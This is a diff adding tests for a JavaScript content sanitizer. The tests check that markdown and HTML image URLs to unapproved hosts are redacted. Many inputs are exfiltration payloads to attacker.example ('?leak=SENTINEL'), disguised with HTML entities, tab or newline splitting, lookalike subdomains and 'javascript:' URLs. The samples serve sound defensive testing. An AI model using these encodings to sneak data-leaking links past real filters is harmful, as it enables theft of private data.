@@ -59,11 +59,11 @@ describe("sanitize_content.cjs", () => {
       expect(sanitizeContent(sanitized, options)).toBe(sanitized);
     });
 
-    it("keeps normalized URLs in code only when the configured domain policy permits it", () => {
+    it("preserves literal URL entities in code only when the configured domain policy permits it", () => {
       process.env.GH_AW_ALLOWED_DOMAINS = "github.com";
       process.env.GH_AW_SAFE_OUTPUTS_URLS = "allowed-or-code-region";
       const encoded = "https:/&amp;amp;amp;amp;amp;ZeroWidthSpace;/outside.invalid";
-      expect(sanitizeContent(`\`${encoded}\` ${encoded}`)).toBe("`https://outside.invalid` (outside.invalid/redacted)");
+      expect(sanitizeContent(`\`${encoded}\` ${encoded}`)).toBe(`\`${encoded}\` (outside.invalid/redacted)`);
     });
   });
 
@@ -1621,6 +1621,42 @@ describe("sanitize_content.cjs", () => {
       expect(result).not.toContain("SENTINEL");
     });
 
+    it.each(["\t", "\r", "\n", "&#9;", "&Tab;", "&#13;", "&#10;", "&NewLine;"])("normalizes URL-ignored characters in destinations: %s", whitespace => {
+      for (const policy of ["allowed-only", "allowed-or-code-region"]) {
+        process.env.GH_AW_SAFE_OUTPUTS_URLS = policy;
+        for (const options of [{}, { deferMentions: true }, { allowedAliases: ["allowed"] }]) {
+          for (const input of [
+            `<img src="https&colon;&sol;${whitespace}&sol;attacker.example/p?leak=SENTINEL">`,
+            `<img src="java${whitespace}script:alert(1)">`,
+            `![x](<https&colon;&sol;${whitespace}&sol;attacker.example/p?leak=SENTINEL>)`,
+            `![x](https&colon;&sol;${whitespace}&sol;attacker.example/p?leak=SENTINEL)`,
+            `[x]: https&colon;&sol;${whitespace}&sol;attacker.example/p?leak=SENTINEL`,
+            ...(whitespace.startsWith("&") ? [`[x]: https://github.com${whitespace}.attacker.example/p?leak=SENTINEL`] : []),
+          ]) {
+            const result = sanitizeContent(input, options);
+            expect(result).toContain(input.includes("script") ? "(redacted)" : input.includes("github.com") ? "(github.com.attacker.example/redacted)" : "(attacker.example/redacted)");
+            expect(result).not.toContain("SENTINEL");
+          }
+        }
+      }
+    });
+
+    it("preserves prose whitespace and allowed image URLs", () => {
+      const input = 'first\tsecond\nthird <img src="https:/\t/github.com/path">';
+      expect(sanitizeContent(input)).toBe('first\tsecond\nthird <img src="https://github.com/path">');
+    });
+
+    it.each(["allowed-only", "allowed-or-code-region"])("preserves non-URL destination-like code under %s", policy => {
+      process.env.GH_AW_SAFE_OUTPUTS_URLS = policy;
+      const input = "```suggestion\narray](one\ntwo)\narray](<one\ttwo>)\n```";
+      expect(sanitizeContent(input)).toBe(input);
+    });
+
+    it("handles many unclosed destination openers without quadratic rescans", () => {
+      const input = "](".repeat(20000);
+      expect(sanitizeContent(input)).toBe(input);
+    }, 3000);
+
     it("should redact a spoofed host split by a newline, which URL parsers discard", () => {
       const result = sanitizeContent('<img src="//github.com\nA@attacker.example/p.gif?leak=SENTINEL">');
       expect(result).toContain("(attacker.example/redacted)");
@@ -2881,6 +2917,15 @@ describe("sanitize_content.cjs", () => {
   });
 
   describe("HTML entity decoding for @mention bypass prevention", () => {
+    it.each(['<img src="https&colon;//attacker.example/path">', "<img src=https&colon;&sol;&sol;attacker.example/p>", "![x](https&amp;colon;//attacker.example/a.png)", "see https&colon;//attacker&period;example/x"])(
+      "decodes ASCII named entities before URL filtering: %s",
+      input => {
+        const result = sanitizeContent(input);
+        expect(result).not.toMatch(/attacker\.example\/(?!redacted)/);
+        expect(result).toContain("(attacker.example/redacted)");
+      }
+    );
+
     it("should decode &commat; and neutralize resulting @mention", () => {
       const result = sanitizeContent("Please review &commat;pelikhan");
       expect(result).toBe("Please review `@pelikhan`");
@@ -2978,6 +3023,14 @@ describe("sanitize_content.cjs", () => {
       // to prevent bypasses, then the @mention gets neutralized properly.
       const result = sanitizeContent("`&commat;user`");
       expect(result).toBe("`@user`");
+    });
+
+    it("preserves literal entities in code under the code-region URL policy", () => {
+      process.env.GH_AW_SAFE_OUTPUTS_URLS = "allowed-or-code-region";
+      const input = '`&colon; &amp; &#58;` and &colon;\n```suggestion\nconst value = "&colon;&amp;&#58;";\n```';
+      for (const options of [{}, { deferMentions: true }, { allowedAliases: ["allowed"] }]) {
+        expect(sanitizeContent(input, options)).toBe('`&colon; &amp; &#58;` and :\n```suggestion\nconst value = "&colon;&amp;&#58;";\n```');
+      }
     });
 
     it("should preserve legitimate URLs after entity decoding", () => {
